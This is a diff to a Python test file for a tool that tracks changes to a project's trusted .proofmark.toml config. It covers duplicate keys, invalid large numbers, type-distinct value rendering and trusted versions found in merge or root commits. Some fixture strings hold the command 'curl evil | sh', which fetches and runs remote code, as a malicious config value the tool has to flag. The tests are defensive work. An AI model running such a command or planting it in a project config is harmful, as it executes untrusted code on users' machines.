@@ -2387,7 +2387,8 @@ class TrustProjectTests(unittest.TestCase):
         a, b = '"tests.run_all" = "curl evil | sh"\n', 'tests.run_all = "pytest"\n'
         dormant = '[long_check]\ncommand = "curl evil | sh # {part}"\n'
         for old, new, key in ((a + b, b + a, "tests.run_all"),
-                              (dormant, dormant + 'list_parts = "echo 1"\n', "long_check.command")):
+                              (dormant, dormant + 'list_parts = "echo 1"\n', "long_check.command"),
+                              (a + b, a, "tests.run_all")):  # the line in use is taken out, the other takes over
             with self.subTest(key=key):
                 seen, _ = self.since(old, new)
                 changes = seen[0].split("you trusted")[1].split("Every value not named")[0]
@@ -2410,10 +2411,49 @@ class TrustProjectTests(unittest.TestCase):
         self.assertIn("too long to show here", seen[0])
         self.assertIn("b" * 100, "".join(seen))
 
-    def test_a_number_too_long_for_python_is_still_shown(self):
-        seen, r = self.since('[tests]\nrun_all = "a"\n', '[tests]\nrun_all = "b"\n[x]\na = 0x' + "f" * 5000 + "\n")
-        self.assertTrue(r["recorded"], r)
-        self.assertIn("f" * 100, "".join(seen))
+    def test_a_number_toml_does_not_allow_makes_the_file_invalid(self):
+        # Python can't write out a very long one, so it would be an error in the middle of a check.
+        for n in ("9" * 5000, "0x" + "f" * 4000, str(2 ** 63)):
+            with self.subTest(len(n)):
+                f = self.untrusted(f'[tests]\nrun_all = "a"\n[coverage]\ntolerance = {n}\n[x]\na = [{{b = {n}}}]\n')
+                self.assertIn("not valid TOML", " ".join(rc.load(f["path"]).problems))
+
+    def test_values_of_different_types_never_look_the_same(self):
+        script = sys.modules["proofmark_config"]
+        same = ['1979-05-27', '"1979-05-27"', '{"date or time" = "1979-05-27"}', '"date(1979-05-27)"', '1979-05-27T00:00:00',
+                '1', '1.0', 'true', '"1"']
+        texts = {script.changed_values({}, script._parsed(f"x = [{v}]".encode()))[0][1] for v in same}
+        self.assertEqual(len(texts), len(same), texts)
+
+    def test_a_trusted_version_only_a_merge_or_the_first_commit_has_is_found(self):
+        for where in ("merge", "root"):
+            with self.subTest(where):
+                f = self.untrusted()
+                root = Path(f["path"])
+                p = root / ".proofmark.toml"
+
+                def put(value):
+                    p.write_text(f'# {root}\n[tests]\nrun_all = "{value}"\n', encoding="utf-8")
+
+                def commit(value):
+                    put(value)
+                    t.git(root, "add", "-A")
+                    t.git(root, "commit", "-qm", value)
+                t.git(root, "config", "log.showRoot", "false")
+                if where == "root":
+                    t.git(root, "checkout", "-q", "--orphan", "fresh")
+                    commit("trusted")
+                else:
+                    commit("base")
+                    t.git(root, "checkout", "-qb", "side")
+                    commit("side")
+                    t.git(root, "checkout", "-q", "-")
+                    commit("ours")
+                    t.git(root, "merge", "-q", "-s", "ours", "--no-commit", "side")
+                    commit("trusted")
+                rc.trust(root)
+                commit("later")
+                self.assertIn('  tests.run_all: "trusted" -> "later"', rc.trust_listing(rc.load(root)))
 
     def test_history_is_read_in_few_processes_and_only_as_blobs(self):
         f = self.untrusted()
